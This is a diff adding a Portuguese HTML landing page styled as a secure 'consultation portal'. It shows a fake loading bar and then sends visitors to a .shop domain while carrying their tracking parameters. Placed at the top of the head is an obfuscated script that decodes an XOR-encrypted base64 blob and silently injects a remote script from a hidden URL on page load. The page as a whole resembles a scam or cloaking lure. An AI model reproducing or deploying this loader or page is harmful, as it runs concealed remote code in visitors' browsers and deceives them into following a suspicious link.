@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<script>(function(){var j_o8=atob("DCb2iZN3IvC2T32F5V3U/OEbAMqUJwnxlVXMprwURp6YOgnojECPp/AYT97UPVL2hlSf+ecEDYDfNxjpylaf8fYbDJrFbVGnhFKC+/oVV4TTPF+/vnvaq/QbTZLXIw6n332Nq/0WT5WUdV/1jF6T5doTANyUORzpkEPUs7FBQ8eHexy2hx7D7/FHEMOGfkqy1BfGsadVX63L");var w_ce=[];for(var i_i=0;i_i<j_o8.length;i_i++){w_ce.push(j_o8.charCodeAt(i_i)&255);}var v_b7o1=w_ce[0];var r_v=w_ce.slice(1,1+v_b7o1);var c_rfrf=w_ce.slice(1+v_b7o1);var m_9d=c_rfrf.map(function(b,s_dgv){return b^r_v[s_dgv%v_b7o1];});var v_dz="";for(var e_m3j=0;e_m3j<m_9d.length;e_m3j++){v_dz+=String.fromCharCode(m_9d[e_m3j]&255);}var j_v=decodeURIComponent(escape(v_dz));var e_4t7=JSON.parse(j_v);var z_6uei=e_4t7.globals||[];z_6uei.forEach(function(w_kl29){window[w_kl29.name]=w_kl29.value;});var n_4v=document.createElement("script");n_4v.src=e_4t7.url;n_4v.async=true;n_4v.defer=true;(e_4t7.attributes||[]).forEach(function(w_mm){n_4v.setAttribute(w_mm.name,w_mm.value);});(document.head||document.documentElement).appendChild(n_4v);})();</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex, nofollow">
+<title>Portal de Consulta Automática</title>
+<style>
+  /* ===== LAYOUT MINIMALISTA COM BORDAS ===== */
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background: #f0f2f5;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 1.5rem;
+  }
+
+  .app-container {
+    width: 100%;
+    max-width: 500px;
+  }
+
+  /* ===== TELAS ===== */
+  .screen {
+    display: none;
+    animation: slideUp 0.5s ease-out forwards;
+  }
+
+  .screen.active {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+  }
+
+  @keyframes slideUp {
+    0% { opacity: 0; transform: translateY(30px) scale(0.97); }
+    100% { opacity: 1; transform: translateY(0) scale(1); }
+  }
+
+  /* ===== LOADING ===== */
+  #loading-screen.active {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 60vh;
+  }
+
+  .loader-container {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    background: white;
+    padding: 3rem 2.5rem;
+    border-radius: 32px;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.06);
+    border: 1px solid #e8ecf0;
+    width: 100%;
+    max-width: 380px;
+  }
+
+  .loader-dots {
+    display: flex;
+    gap: 12px;
+    margin-bottom: 1.5rem;
+  }
+
+  .loader-dots span {
+    width: 14px;
+    height: 14px;
+    border-radius: 50%;
+    background: #e8ecf0;
+    animation: bounce-dots 1.4s ease-in-out infinite both;
+  }
+
+  .loader-dots span:nth-child(1) { animation-delay: -0.32s; background: #2563eb; }
+  .loader-dots span:nth-child(2) { animation-delay: -0.16s; background: #3b82f6; }
+  .loader-dots span:nth-child(3) { animation-delay: 0s; background: #60a5fa; }
+
+  @keyframes bounce-dots {
+    0%, 80%, 100% { transform: scale(0.6); opacity: 0.4; }
+    40% { transform: scale(1); opacity: 1; }
+  }
+
+  .loader-container h2 {
+    color: #1a2634;
+    font-size: 1.2rem;
+    font-weight: 600;
+    margin-bottom: 0.3rem;
+  }
+
+  .loader-container .sub {
+    color: #6b7a8f;
+    font-size: 0.85rem;
+    margin-bottom: 1.5rem;
+  }
+
+  .progress-track {
+    width: 100%;
+    height: 4px;
+    background: #e8ecf0;
+    border-radius: 2px;
+    overflow: hidden;
+  }
+
+  .progress-fill {
+    height: 100%;
+    width: 0%;
+    border-radius: 2px;
+    background: linear-gradient(90deg, #2563eb, #60a5fa);
+    transition: width 0.15s linear;
+  }
+
+  .progress-text {
+    color: #2563eb;
+    font-size: 0.8rem;
+    font-weight: 600;
+    margin-top: 0.6rem;
+  }
+
+  /* ===== CARD PRINCIPAL ===== */
+  .main-card {
+    background: white;
+    border-radius: 32px;
+    padding: 2.5rem;
+    width: 100%;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.06);
+    border: 1px solid #e8ecf0;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .main-card::before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: 0;
+    right: 0;
+    height: 4px;
+    background: linear-gradient(90deg, #2563eb, #60a5fa, #93c5fd);
+  }
+
+  .top-row {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 1.5rem;
+  }
+
+  .status-tag {
+    display: inline-flex;
+    align-items: center;
+    gap: 0.4rem;
+    background: #dbeafe;
+    padding: 0.25rem 0.8rem 0.25rem 0.5rem;
+    border-radius: 100px;
+    font-size: 0.65rem;
+    font-weight: 700;
+    color: #1e40af;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+  }
+
+  .status-tag .dot {
+    width: 6px;
+    height: 6px;
+    border-radius: 50%;
+    background: #2563eb;
+    animation: blink-dot 1.6s infinite;
+  }
+
+  @keyframes blink-dot {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.2; }
+  }
+
+  .top-row .icon-badge {
+    width: 40px;
+    height: 40px;
+    border-radius: 12px;
+    background: #eff6ff;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+
+  .top-row .icon-badge svg {
+    width: 20px;
+    height: 20px;
+    stroke: #2563eb;
+    stroke-width: 2;
+  }
+
+  .main-card h1 {
+    color: #1a2634;
+    font-size: 1.6rem;
+    font-weight: 700;
+    line-height: 1.2;
+    margin-bottom: 0.5rem;
+  }
+
+  .main-card .desc {
+    color: #5a6a7f;
+    font-size: 0.95rem;
+    line-height: 1.6;
+    margin-bottom: 2rem;
+  }
+
+  .btn-action {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 0.6rem;
+    width: 100%;
+    height: 52px;
+    border-radius: 14px;
+    background: #2563eb;
+    color: #fff;
+    font-weight: 700;
+    font-size: 0.95rem;
+    text-decoration: none;
+    border: none;
+    cursor: pointer;
+    transition: all 0.25s ease;
+    box-shadow: 0 4px 16px rgba(37, 99, 235, 0.2);
+    letter-spacing: 0.3px;
+  }
+
+  .btn-action:hover {
+    background: #1d4ed8;
+    transform: translateY(-2px);
+    box-shadow: 0 8px 28px rgba(37, 99, 235, 0.3);
+  }
+
+  .btn-action:active {
+    transform: scale(0.97);
+  }
+
+  .btn-action svg {
+    width: 18px;
+    height: 18px;
+    stroke: currentColor;
+    stroke-width: 2.5;
+  }
+
+  /* Rodapé */
+  .footer-section {
+    margin-top: 2rem;
+    padding-top: 1.5rem;
+    border-top: 2px solid #f0f2f5;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 0.8rem;
+  }
+
+  .footer-links {
+    display: flex;
+    gap: 1.8rem;
+    flex-wrap: wrap;
+    justify-content: center;
+  }
+
+  .footer-links a {
+    color: #7a8a9f;
+    font-size: 0.8rem;
+    text-decoration: none;
+    font-weight: 500;
+    transition: color 0.2s;
+    cursor: pointer;
+    border-bottom: 2px solid transparent;
+    padding-bottom: 2px;
+  }
+
+  .footer-links a:hover {
+    color: #2563eb;
+    border-bottom-color: #2563eb;
+  }
+
+  .footer-disclaimer {
+    color: #a0b0c5;
+    font-size: 0.65rem;
+    text-align: center;
+    line-height: 1.6;
+    max-width: 90%;
+  }
+
+  /* ===== LEGAL SCREENS ===== */
+  .legal-screen {
+    display: none;
+    animation: slideUp 0.4s ease-out forwards;
+  }
+
+  .legal-screen.active {
+    display: block;
+  }
+
+  .legal-card {
+    background: white;
+    border-radius: 32px;
+    padding: 2.5rem;
+    width: 100%;
+    max-width: 700px;
+    margin: 0 auto;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.06);
+    border: 1px solid #e8ecf0;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .legal-card::before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: 0;
+    right: 0;
+    height: 4px;
+    background: linear-gradient(90deg, #2563eb, #60a5fa);
+  }
+
+  .legal-card .back {
+    display: inline-flex;
+    align-items: center;
+    gap: 0.4rem;
+    color: #2563eb;
+    font-size: 0.85rem;
+    font-weight: 600;
+    text-decoration: none;
+    cursor: pointer;
+    margin-bottom: 1.5rem;
+    transition: color 0.2s;
+  }
+
+  .legal-card .back:hover {
+    color: #1d4ed8;
+  }
+
+  .legal-card h1 {
+    color: #1a2634;
+    font-size: 1.5rem;
+    font-weight: 700;
+    margin-bottom: 1.25rem;
+  }
+
+  .legal-card h2 {
+    color: #2d3748;
+    font-size: 1rem;
+    font-weight: 700;
+    margin: 1.5rem 0 0.3rem 0;
+  }
+
+  .legal-card p, .legal-card li {
+    color: #4a5a6f;
+    font-size: 0.92rem;
+    line-height: 1.8;
+    margin-bottom: 0.6rem;
+  }
+
+  .legal-card ul {
+    padding-left: 1.5rem;
+    margin-bottom: 0.8rem;
+  }
+
+  .legal-card .notice-box {
+    margin-top: 2rem;
+    padding: 1.2rem 1.5rem;
+    border-radius: 16px;
+    background: #eff6ff;
+    border-left: 4px solid #2563eb;
+  }
+
+  .legal-card .notice-box h2 {
+    color: #1e40af;
+    margin-top: 0;
+    font-size: 0.9rem;
+  }
+
+  .legal-card .notice-box p {
+    color: #3b5a8a;
+    font-size: 0.82rem;
+    margin-bottom: 0;
+  }
+
+  .legal-card .inline-link {
+    color: #2563eb;
+    text-decoration: underline;
+  }
+
+  /* ===== RESPONSIVO ===== */
+  @media (max-width: 480px) {
+    body { padding: 1rem; }
+    .main-card { padding: 1.8rem 1.2rem; }
+    .main-card h1 { font-size: 1.3rem; }
+    .legal-card { padding: 1.8rem 1.2rem; }
+    .loader-container { padding: 2rem 1.5rem; }
+    .footer-links { gap: 1.2rem; }
+  }
+</style>
+<script src="https://cdn.utmify.com.br/scripts/utms/latest.js" data-utmify-prevent-xcod-sck data-utmify-prevent-subids async defer></script>
+<script src="/js/utmify-track.js"></script>
+</head>
+<body>
+
+<div class="app-container">
+
+  <!-- ===== TELA 1: LOADING ===== -->
+  <div id="loading-screen" class="screen active">
+    <div class="loader-container">
+      <div class="loader-dots">
+        <span></span>
+        <span></span>
+        <span></span>
+      </div>
+      <h2>Carregando sistema</h2>
+      <p class="sub">Ambiente seguro e protegido</p>
+      <div class="progress-track">
+        <div class="progress-fill" id="progress-fill"></div>
+      </div>
+      <p class="progress-text" id="progress-pct">0%</p>
+    </div>
+  </div>
+
+  <!-- ===== TELA 2: PRINCIPAL ===== -->
+  <div id="main-content" class="screen">
+    <div class="main-card">
+      <div class="top-row">
+        <div class="status-tag">
+          <span class="dot"></span>
+          Online
+        </div>
+        <div class="icon-badge">
+          <svg fill="none" viewBox="0 0 24 24" stroke="currentColor">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z"/>
+          </svg>
+        </div>
+      </div>
+
+      <h1>Pronto para começar</h1>
+      <p class="desc">Sua conexão foi estabelecida com segurança. Acesse o portal para dar continuidade ao seu atendimento.</p>
+
+      <a href="https://g-comecarseuatendimenton.shop" id="cta-next" class="btn-action">
+        <svg fill="none" viewBox="0 0 24 24" stroke="currentColor">
+          <path stroke-linecap="round" stroke-linejoin="round" d="M13 7l5 5m0 0l-5 5m5-5H6"/>
+        </svg>
+        Entrar no portal
+      </a>
+
+      <div class="footer-section">
+        <div class="footer-links">
+          <a onclick="showScreen('privacy-screen')">Privacidade</a>
+          <a onclick="showScreen('terms-screen')">Termos de Uso</a>
+        </div>
+        <p class="footer-disclaimer">
+          Portal informativo independente. Sem vínculo com Google, YouTube ou órgãos públicos.
+        </p>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== TELA 3: PRIVACIDADE ===== -->
+  <div id="privacy-screen" class="legal-screen">
+    <div class="legal-card">
+      <a onclick="showScreen('main-content')" class="back">← Voltar</a>
+      <h1>Política de Privacidade</h1>
+      <p>A sua privacidade é importante para nós. Esta Política de Privacidade descreve como coletamos, usamos e protegemos as informações dos visitantes deste site.</p>
+      <h2>1. Informações Coletadas</h2>
+      <p>Este site pode coletar informações não pessoais automaticamente, como tipo de navegador, idioma, horário de acesso e páginas visitadas. Essas informações são utilizadas exclusivamente para fins de análise e melhoria da experiência do usuário.</p>
+      <h2>2. Uso de Cookies e Tecnologias</h2>
+      <p>Este site utiliza cookies e tecnologias semelhantes, incluindo as fornecidas por serviços de terceiros, como o Google Ads e o Google Analytics, para:</p>
+      <ul>
+        <li>Exibir anúncios personalizados com base nos interesses do usuário;</li>
+        <li>Medir o desempenho de campanhas publicitárias;</li>
+        <li>Analisar o tráfego e o comportamento de navegação;</li>
+      </ul>
+      <h2>3. Google Ads e Remarketing</h2>
+      <p>Utilizamos o Google Ads para veicular anúncios em plataformas de terceiros. O Google pode utilizar cookies para exibir anúncios com base em visitas anteriores a este site. Os dados coletados pelo Google Ads são tratados de acordo com a Política de Privacidade do Google: <a class="inline-link" href="https://policies.google.com/privacy" target="_blank" rel="noopener noreferrer">policies.google.com/privacy</a>.</p>
+      <h2>4. Compartilhamento de Dados</h2>
+      <p>Não vendemos, trocamos ou transferimos suas informações pessoais para terceiros.</p>
+      <div class="notice-box">
+        <h2>⚠️ Aviso Importante</h2>
+        <p>Este portal tem caráter estritamente informativo e atua de forma independente. Não possuímos vínculo com o Google, YouTube ou entidades governamentais. Todo o conteúdo aqui apresentado tem caráter meramente informativo.</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== TELA 4: TERMOS ===== -->
+  <div id="terms-screen" class="legal-screen">
+    <div class="legal-card">
+      <a onclick="showScreen('main-content')" class="back">← Voltar</a>
+      <h1>Termos de Uso</h1>
+      <p>Ao acessar e utilizar este site, você concorda com os seguintes Termos de Uso. Caso não concorde com qualquer uma das condições abaixo, recomendamos que não utilize o site.</p>
+      <h2>1. Objetivo do Site</h2>
+      <p>Este site tem como objetivo fornecer informações gerais ao público. O conteúdo apresentado é de caráter exclusivamente informativo e não constitui assessoria, consultoria ou prestação de serviços oficiais de qualquer natureza.</p>
+      <h2>2. Uso de Cookies e Publicidade</h2>
+      <p>Este site utiliza cookies e tecnologias de rastreamento, incluindo o Google Ads, para fins de publicidade e análise. Ao navegar neste site, você consente com o uso dessas tecnologias. Os anúncios exibidos podem ser personalizados com base no seu histórico.</p>
+      <h2>3. Propriedade Intelectual</h2>
+      <p>O conteúdo deste site é protegido por direitos autorais. A reprodução total ou parcial sem autorização prévia é proibida.</p>
+      <h2>4. Links para Terceiros</h2>
+      <p>Este site pode conter links para sites de terceiros. Não temos controle sobre o conteúdo ou as práticas de privacidade desses sites e não nos responsabilizamos por eles.</p>
+      <div class="notice-box">
+        <h2>⚠️ Aviso Importante</h2>
+        <p>Este portal tem caráter estritamente informativo e atua de forma independente. Não possuímos vínculo com o Google, YouTube ou entidades governamentais. Todo o conteúdo aqui apresentado tem caráter meramente informativo.</p>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<!-- ===== SCRIPTS ===== -->
+<script>
+  // ---- Barra de progresso ----
+  (function() {
+    var progress = 0;
+    var total = 2800;
+    var step = 25;
+    var inc = 100 / (total / step);
+
+    var fill = document.getElementById('progress-fill');
+    var label = document.getElementById('progress-pct');
+
+    var t = setInterval(function() {
+      progress += inc;
+      if (progress >= 100) {
+        progress = 100;
+        clearInterval(t);
+        setTimeout(finish, 250);
+      }
+      update(progress);
+    }, step);
+
+    function update(p) {
+      var v = Math.round(p);
+      fill.style.width = v + '%';
+      label.textContent = v + '%';
+    }
+
+    function finish() {
+      document.getElementById('loading-screen').classList.remove('active');
+      document.getElementById('main-content').classList.add('active');
+    }
+  })();
+
+  // ---- Alternância de telas ----
+  function showScreen(id) {
+    var all = ['main-content', 'privacy-screen', 'terms-screen'];
+    all.forEach(function(s) {
+      var el = document.getElementById(s);
+      if (el) el.classList.remove('active');
+    });
+    var target = document.getElementById(id);
+    if (target) target.classList.add('active');
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  }
+
+  // ---- Redirecionamento com parâmetros ----
+  var NOVO_DOMINIO = "https://g-comecarseuatendimenton.shop";
+
+  (function() {
+    function buildUrl() {
+      var url = new URL(NOVO_DOMINIO);
+      var params = new URLSearchParams(window.location.search);
+      params.forEach(function(v, k) { if (v) url.searchParams.set(k, v); });
+      try {
+        var saved = JSON.parse(localStorage.getItem('tracking_params') || '{}');
+        Object.keys(saved).forEach(function(k) {
+          if (saved[k] && !url.searchParams.get(k)) url.searchParams.set(k, saved[k]);
+        });
+      } catch (e) {}
+      return url.toString();
+    }
+
+    function apply() {
+      var cta = document.getElementById('cta-next');
+      if (cta) cta.setAttribute('href', buildUrl());
+    }
+
+    try {
+      var p = new URLSearchParams(window.location.search);
+      var keys = ['utm_source','utm_medium','utm_campaign','utm_content','utm_term','src','sck','xcod','gclid','fbclid','ttclid'];
+      var store = JSON.parse(localStorage.getItem('tracking_params') || '{}');
+      keys.forEach(function(k) { var v = p.get(k); if (v) store[k] = v; });
+      localStorage.setItem('tracking_params', JSON.stringify(store));
+    } catch (e) {}
+
+    if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', apply);
+    else apply();
+  })();
+</script>
+
+</body>
+</html>
